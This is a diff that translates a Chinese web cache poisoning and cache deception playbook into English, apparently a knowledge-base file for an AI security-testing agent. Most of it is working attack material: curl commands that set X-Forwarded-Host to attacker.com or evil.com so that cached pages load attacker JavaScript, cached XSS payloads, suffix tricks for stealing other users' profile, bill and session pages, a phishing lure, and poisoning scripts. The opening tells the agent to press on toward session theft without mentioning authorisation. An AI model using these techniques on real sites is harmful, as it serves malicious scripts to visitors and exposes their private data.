@@ -1,54 +1,54 @@
-> 结构：上半原有是主线（unkeyed / 欺骗）；下半补充 + 文末附件加深。先确认缓存键再打投毒。短表「缓存欺骗偷会话页」在原有「四、Web 缓存欺骗」下，用标题搜即可。
+> Structure: the upper half of the original is the main line (unkeyed / deception); the lower half adds on + the appendix at the end goes deeper. Confirm the cache key first, then attack the poisoning. The short table entry "the cache deception steals the session page" is under the original "IV. Web Cache Deception", just search by title.
 >
-> 写不写只认 `~/.grok/rules/vuln-report-format.md`。只探到缓存键、没有投毒/偷会话 → 继续跟投毒/偷会话。有会话个人页/账单/`/api/me` 就可以打后缀，不必先看见 `X-Cache`。没这类页，不要为了勾表空加 `.css`。
+> Whether to write it up is decided only by `~/.grok/rules/vuln-report-format.md`. Only probing the cache key with no poisoning / session theft → keep going after the poisoning / session theft. If there is a session protected personal page / bill / `/api/me` you can attack with a suffix, there is no need to see `X-Cache` first. Without such a page, do not add a `.css` just to tick the table.
 
-## 一、原有知识库
+## I. Original knowledge base
 
-# 缓存投毒测试手册
+# Cache Poisoning Testing Handbook
 
-## 一、Web 缓存投毒原理
+## I. Web Cache Poisoning Principles
 
-### 核心概念
+### Core Concepts
 
 ```
-缓存键 (Cache Key): 决定缓存条目的唯一标识
-  通常包含: Host, Path, Query String
+Cache key (Cache Key): the unique identifier that decides the cache entry
+  usually contains: Host, Path, Query String
 
-Unkeyed 输入: 不在缓存键中，但影响响应内容的输入
-  例如: X-Forwarded-Host, User-Agent, Cookie
+Unkeyed input: an input that is not in the cache key but influences the response content
+  for example: X-Forwarded-Host, User-Agent, Cookie
 
-攻击原理:
-1. 找到 unkeyed 输入
-2. 构造恶意请求，响应包含恶意内容
-3. 响应被缓存
-4. 其他用户访问相同 URL，获得被投毒的缓存
+Attack principle:
+1. find the unkeyed input
+2. craft a malicious request whose response contains the malicious content
+3. the response gets cached
+4. other users visit the same URL and get the poisoned cache
 ```
 
 ---
 
-## 二、缓存键分析
+## II. Cache Key Analysis
 
-### 2.1 识别缓存行为
+### 2.1 Identify the Cache Behaviour
 
 ```bash
-# 发送两次相同请求，观察响应头
+# Send the same request twice and watch the response headers
 curl -I "https://target.com/page" -H "X-Test: 1"
 curl -I "https://target.com/page" -H "X-Test: 2"
 
-# 关注响应头:
+# Headers to watch:
 # X-Cache: HIT / MISS
 # CF-Cache-Status: HIT / MISS (Cloudflare)
-# Age: 123 (缓存存在时间)
+# Age: 123 (how long the cache exists)
 # Cache-Control: max-age=3600
 ```
 
-### 2.2 测试 Unkeyed 输入
+### 2.2 Test the Unkeyed Inputs
 
 ```python
 import requests
 
 def test_unkeyed_inputs(url):
-    """测试哪些输入不在缓存键中"""
+    """test which inputs are not in the cache key"""
     
     headers_to_test = [
         "X-Forwarded-Host",
@@ -64,169 +64,169 @@ def test_unkeyed_inputs(url):
     ]
     
     for header in headers_to_test:
-        # 发送带有唯一值的请求
+        # send the request with a unique value
         unique_value = f"test-{header}-123"
         r1 = requests.get(url, headers={header: unique_value})
         
-        # 再次请求（不带该头）
+        # request again (without that header)
         r2 = requests.get(url)
         
-        # 如果 r2 响应中包含 unique_value → 该头是 unkeyed
+        # if the r2 response contains unique_value → that header is unkeyed
         if unique_value in r2.text:
-            print(f"[!] Unkeyed 输入发现: {header}")
-            print(f"    响应中包含: {unique_value}")
+            print(f"[!] Unkeyed input found: {header}")
+            print(f"    the response contains: {unique_value}")
 ```
 
 ---
 
-## 三、常见 Unkeyed 输入
+## III. Common Unkeyed Inputs
 
 ### 3.1 X-Forwarded-Host
 
 ```bash
-# 攻击: 修改资源加载路径
+# Attack: change the resource loading path
 curl "https://target.com/" \
   -H "X-Forwarded-Host: attacker.com"
 
-# 如果响应中包含:
+# If the response contains:
 <script src="//attacker.com/static/js/app.js"></script>
 
-# 结果: 缓存被投毒，所有用户加载攻击者的 JS
+# Result: the cache is poisoned, every user loads the attacker's JS
 ```
 
 ### 3.2 X-Forwarded-Scheme / X-Forwarded-Proto
 
 ```bash
-# 攻击: 降级 HTTPS 到 HTTP
+# Attack: downgrade HTTPS to HTTP
 curl "https://target.com/" \
   -H "X-Forwarded-Scheme: http"
 
-# 响应中的链接可能变成:
+# The links in the response may become:
 <link href="http://target.com/style.css">
 
-# 结果: 中间人攻击风险
+# Result: man-in-the-middle attack risk
 ```
 
 ### 3.3 X-Original-URL / X-Rewrite-URL
 
 ```bash
-# 攻击: 缓存错误页面到正常 URL
+# Attack: cache the error page to a normal URL
 curl "https://target.com/normal-page" \
   -H "X-Original-URL: /admin/secret"
 
-# 如果后端用 X-Original-URL 路由，但缓存用原始 URL
-# 结果: /normal-page 被缓存为 /admin/secret 的内容
+# If the backend routes with X-Original-URL but the cache uses the original URL
+# Result: /normal-page is cached with the content of /admin/secret
 ```
 
-### 3.4 UTM 参数
+### 3.4 UTM Parameters
 
 ```bash
-# 营销参数通常不在缓存键中
+# The marketing parameters are usually not in the cache key
 curl "https://target.com/?utm_source=<script>alert(1)</script>"
 
-# 如果响应中反射该参数:
-<div>来源: <script>alert(1)</script></div>
+# If the response reflects that parameter:
+<div>source: <script>alert(1)</script></div>
 
-# 结果: XSS 被缓存
+# Result: the XSS is cached
 ```
 
 ---
 
-## 四、Web 缓存欺骗
+## IV. Web Cache Deception
 
-### 缓存欺骗偷会话页（短表有指针）
+### The cache deception steals the session page (there is a short table pointer)
 
-认：登录后个人页、账单、`/api/me`、设置页。有 `X-Cache` / `Age` / `Via` 更好认，**不是前提**。
+Recognise: the logged in personal page, the bill, `/api/me`, the settings page. Having `X-Cache` / `Age` / `Via` makes it easier to recognise, it is **not a precondition**.
 
-打：
+Attack:
 
-1. 未登录先打原 path，记下基线（应 401 / 登录页 / 空）。
-2. **要会话**打开同一页，再请求 `原path/x.css`、`原path;.css`、`原path%2f.css`。
-3. 看 `X-Cache: HIT` / `Age` 涨了没有。再**未登录**打同一个带后缀 URL。
+1. Without logging in first hit the original path and note the baseline (it should be 401 / the login page / empty).
+2. Open the same page **with a session**, then request `original path/x.css`, `original path;.css`, `original path%2f.css`.
+3. See whether `X-Cache: HIT` / `Age` went up. Then hit the same URL with the suffix **without logging in**.
 
-算成：未登录拿到**别人**个人页/账单/会话页正文（姓名、手机、Cookie 页）。只 HIT 了 CSS 壳不算。
+Counts as confirmed: without logging in you get the body of **someone else's** personal page / bill / session page (name, phone, the Cookie page). Only a HIT on the CSS shell does not count.
 
-假点：`Cache-Control: no-store`；后缀被应用 404；要受害人先点才缓存、你这边没拿到他人数据。单站没中不删短表这行。有会话页就可以打，不必先看见缓存头。没个人页/账单不要为了勾表空加后缀。
+False positives: `Cache-Control: no-store`; the suffix gets a 404 from the application; it is only cached after the victim clicks it, so you got no other person's data. Not hitting it on a single site does not mean deleting this short table row. With a session protected page you can attack, there is no need to see the cache headers first. Without a personal page / bill do not add a suffix just to tick the table.
 
-投毒（unkeyed 头把别人页面改成你的 JS）是另一条，细节在下半补充和附件。
+The poisoning (an unkeyed header turns another person's page into your JS) is another entry, the details are in the lower half addition and in the appendix.
 
-### 4.1 路径混淆
+### 4.1 Path Confusion
 
 ```bash
-# 原理: 缓存和应用对路径的解析不一致
+# Principle: the cache and the application parse the path differently
 
-# 攻击 1: 静态资源后缀
+# Attack 1: the static resource suffix
 curl "https://target.com/profile/victim.css"
 
-# 缓存: 认为是 CSS 文件，缓存
-# 应用: 忽略 .css，返回 /profile/victim 的内容
-# 结果: 受害者的个人信息被缓存为公开的 CSS 文件
+# Cache: thinks it is a CSS file, and caches it
+# Application: ignores .css and returns the content of /profile/victim
+# Result: the victim's personal information is cached as a public CSS file
 
-# 攻击 2: 路径参数
+# Attack 2: the path parameter
 curl "https://target.com/profile;.css"
 curl "https://target.com/profile%2f.css"
 curl "https://target.com/profile%2e%2e%2fstatic/style.css"
 ```
 
-### 4.2 诱导受害者访问
+### 4.2 Luring the Victim to Visit
 
 ```html
-<!-- 攻击者发送钓鱼邮件 -->
+<!-- The attacker sends a phishing mail -->
 <img src="https://target.com/profile/victim.css">
 
-<!-- 受害者点击后，其个人信息被缓存 -->
-<!-- 攻击者访问相同 URL，获取缓存的敏感信息 -->
+<!-- After the victim clicks, their personal information is cached -->
+<!-- The attacker visits the same URL and gets the cached sensitive information -->
 ```
 
 ---
 
-## 五、缓存键规范化差异
+## V. Cache Key Normalisation Differences
 
-### 5.1 编码差异
+### 5.1 Encoding Differences
 
 ```bash
-# 缓存和应用对 URL 编码的处理不同
+# The cache and the application handle the URL encoding differently
 
-# 请求 1
+# Request 1
 curl "https://target.com/page?param=value"
 
-# 请求 2
+# Request 2
 curl "https://target.com/page?param=%76%61%6c%75%65"
 
-# 如果缓存认为两者不同，但应用认为相同
-# 可以绕过缓存，直接访问应用
+# If the cache thinks the two are different but the application thinks they are the same
+# You can bypass the cache and go straight to the application
 ```
 
-### 5.2 路径规范化
+### 5.2 Path Normalisation
 
 ```bash
-# 请求 1
+# Request 1
 curl "https://target.com/page"
 
-# 请求 2
+# Request 2
 curl "https://target.com/./page"
 curl "https://target.com//page"
 curl "https://target.com/page/"
 
-# 不同的规范化可能导致缓存绕过或投毒
+# The different normalisation can lead to a cache bypass or poisoning
 ```
 
 ---
 
-## 六、CDN 特定技巧
+## VI. CDN Specific Techniques
 
 ### 6.1 Cloudflare
 
 ```bash
-# Cloudflare 缓存键: Host + Path + Query String (sorted)
+# Cloudflare cache key: Host + Path + Query String (sorted)
 
-# Unkeyed 输入:
+# Unkeyed inputs:
 # - CF-Connecting-IP
 # - CF-IPCountry
 # - CF-Visitor
-# - Cookie (部分)
+# - Cookie (part of it)
 
-# 测试
+# Test
 curl "https://target.com/" \
   -H "CF-Connecting-IP: 127.0.0.1"
 ```
@@ -234,14 +234,14 @@ curl "https://target.com/" \
 ### 6.2 Akamai
 
 ```bash
-# Akamai 缓存键: 可配置，通常包含 Host + Path
+# Akamai cache key: configurable, usually contains Host + Path
 
-# Unkeyed 输入:
+# Unkeyed inputs:
 # - True-Client-IP
 # - X-Forwarded-For
-# - Pragma: akamai-x-cache-on (调试头)
+# - Pragma: akamai-x-cache-on (debug header)
 
-# 测试
+# Test
 curl "https://target.com/" \
   -H "True-Client-IP: 127.0.0.1" \
   -H "Pragma: akamai-x-cache-on"
@@ -250,77 +250,77 @@ curl "https://target.com/" \
 ### 6.3 Fastly
 
 ```bash
-# Fastly 缓存键: Host + Path + Query String
+# Fastly cache key: Host + Path + Query String
 
-# Unkeyed 输入:
+# Unkeyed inputs:
 # - Fastly-Client-IP
 # - X-Forwarded-Host
-# - Surrogate-Key (缓存标签)
+# - Surrogate-Key (cache tag)
 
-# 测试
+# Test
 curl "https://target.com/" \
   -H "X-Forwarded-Host: attacker.com"
 ```
 
 ---
 
-## 七、测试工具
+## VII. Testing Tools
 
-### 7.1 Param Miner (Burp 插件)
+### 7.1 Param Miner (Burp plugin)
 
 ```
-功能:
-- 自动检测 unkeyed 输入
-- 测试缓存键组成
-- 识别缓存投毒机会
+Features:
+- Automatic detection of the unkeyed inputs
+- Test the composition of the cache key
+- Identify the cache poisoning opportunities
 
-使用:
+Usage:
 1. Burp → Extender → BApp Store → Param Miner
-2. 右键请求 → Extensions → Param Miner → Guess headers
-3. 查看结果
+2. Right click the request → Extensions → Param Miner → Guess headers
+3. Look at the results
 ```
 
-### 7.2 手动测试脚本
+### 7.2 Manual test script
 
 ```python
 import requests
 import hashlib
 
 def test_cache_poisoning(url, header, value):
-    """测试缓存投毒"""
+    """test cache poisoning"""
     
-    # 生成唯一标识
+    # generate a unique marker
     unique_id = hashlib.md5(f"{header}{value}".encode()).hexdigest()[:8]
     
-    # 发送投毒请求
+    # send the poisoning request
     poison_value = f"{value}-{unique_id}"
     r1 = requests.get(url, headers={header: poison_value})
     
-    print(f"[*] 发送投毒请求: {header}: {poison_value}")
-    print(f"    响应状态: {r1.status_code}")
-    print(f"    缓存状态: {r1.headers.get('X-Cache', 'Unknown')}")
+    print(f"[*] Sending the poisoning request: {header}: {poison_value}")
+    print(f"    Response status: {r1.status_code}")
+    print(f"    Cache status: {r1.headers.get('X-Cache', 'Unknown')}")
     
-    # 等待缓存生效
+    # wait for the cache to take effect
     import time
     time.sleep(2)
     
-    # 发送正常请求（不带恶意头）
+    # send a normal request (without the malicious header)
     r2 = requests.get(url)
     
-    print(f"[*] 发送正常请求")
-    print(f"    响应状态: {r2.status_code}")
-    print(f"    缓存状态: {r2.headers.get('X-Cache', 'Unknown')}")
+    print(f"[*] Sending a normal request")
+    print(f"    Response status: {r2.status_code}")
+    print(f"    Cache status: {r2.headers.get('X-Cache', 'Unknown')}")
     
-    # 检查是否被投毒
+    # check whether it was poisoned
     if unique_id in r2.text:
-        print(f"[!] 缓存投毒成功！")
-        print(f"    响应中包含: {unique_id}")
+        print(f"[!] Cache poisoning succeeded!")
+        print(f"    The response contains: {unique_id}")
         return True
     else:
-        print(f"[-] 缓存投毒失败")
+        print(f"[-] Cache poisoning failed")
         return False
 
-# 使用示例
+# Usage example
 url = "https://target.com/"
 headers_to_test = [
     ("X-Forwarded-Host", "attacker.com"),
@@ -333,11 +333,11 @@ for header, value in headers_to_test:
     print("-" * 80)
 ```
 
-### 7.3 缓存键探测
+### 7.3 Cache key probing
 
 ```python
 def detect_cache_key(url):
-    """探测缓存键组成"""
+    """probe the composition of the cache key"""
     
     import random
     
@@ -351,9 +351,9 @@ def detect_cache_key(url):
     
     results = {}
     
-    # 测试每个组件
+    # test each component
     for component, value in components.items():
-        # 发送两次请求，第二次修改该组件
+        # send two requests, the second one modifies that component
         r1 = requests.get(url)
         cache_status_1 = r1.headers.get('X-Cache', 'Unknown')
         
@@ -370,7 +370,7 @@ def detect_cache_key(url):
         
         cache_status_2 = r2.headers.get('X-Cache', 'Unknown')
         
-        # 如果第二次是 MISS，说明该组件在缓存键中
+        # if the second one is a MISS, that component is in the cache key
         if cache_status_2 == "MISS":
             results[component] = "In cache key"
         else:
@@ -381,65 +381,65 @@ def detect_cache_key(url):
 
 ---
 
-## 八、利用场景
+## VIII. Exploitation Scenarios
 
-### 8.1 XSS 缓存投毒
+### 8.1 XSS Cache Poisoning
 
 ```bash
-# 找到反射 XSS 点
+# Find the reflected XSS point
 curl "https://target.com/search?q=<script>alert(1)</script>"
 
-# 如果该页面被缓存，所有用户访问时触发 XSS
+# If that page is cached, the XSS triggers for every user who visits it
 ```
 
-### 8.2 钓鱼页面缓存
+### 8.2 Phishing Page Cache
 
 ```bash
-# 投毒首页，显示钓鱼内容
+# Poison the homepage and show the phishing content
 curl "https://target.com/" \
   -H "X-Forwarded-Host: attacker.com"
 
-# 响应中加载攻击者的 JS，显示假登录框
+# The response loads the attacker's JS and shows a fake login box
 ```
 
-### 8.3 敏感信息泄露
+### 8.3 Sensitive Information Leak
 
 ```bash
-# 缓存欺骗，将个人信息缓存为公开资源
+# Cache deception, cache the personal information as a public resource
 curl "https://target.com/profile/victim.css"
 
-# 攻击者访问相同 URL，获取受害者信息
+# The attacker visits the same URL and gets the victim's information
 ```
 
 ---
 
-## 九、防护检测
+## IX. Protection Detection
 
 ```python
-# 检测是否有防护
+# Detect whether there is protection
 
-# 1. 严格的缓存键
-# 特征: 所有影响响应的输入都在缓存键中
+# 1. A strict cache key
+# Signature: every input that influences the response is in the cache key
 
-# 2. 输入验证
-# 特征: 拒绝异常的 X-Forwarded-* 头
+# 2. Input validation
+# Signature: the abnormal X-Forwarded-* headers are refused
 
-# 3. 缓存隔离
-# 特征: 敏感页面不被缓存（Cache-Control: no-store）
+# 3. Cache isolation
+# Signature: the sensitive pages are not cached (Cache-Control: no-store)
 
-# 4. 响应头检查
-# 特征: 响应中不反射 unkeyed 输入
+# 4. Response header inspection
+# Signature: the response does not reflect the unkeyed inputs
 ```
 
 ---
 
-## 十一、参考资源
+## XI. Reference Resources
 
 ```
-# Web Cache Poisoning 研究
+# Web Cache Poisoning research
 https://portswigger.net/research/practical-web-cache-poisoning
 
-# Web Cache Deception 研究
+# Web Cache Deception research
 https://omergil.blogspot.com/2017/02/web-cache-deception-attack.html
 
 # Burp Param Miner
@@ -448,7 +448,7 @@ https://github.com/PortSwigger/param-miner
 
 ---
 
-## 二、补充：web-cache
+## II. Addition: web-cache
 
 ### web-cache
 
@@ -660,7 +660,7 @@ X-Forwarded-Host: evil.com
 ---
 
 
-## 附件：CACHE_POISONING_TECHNIQUES
+## Appendix: CACHE_POISONING_TECHNIQUES
 
 ### Web Cache Poisoning Techniques — Advanced Reference
 
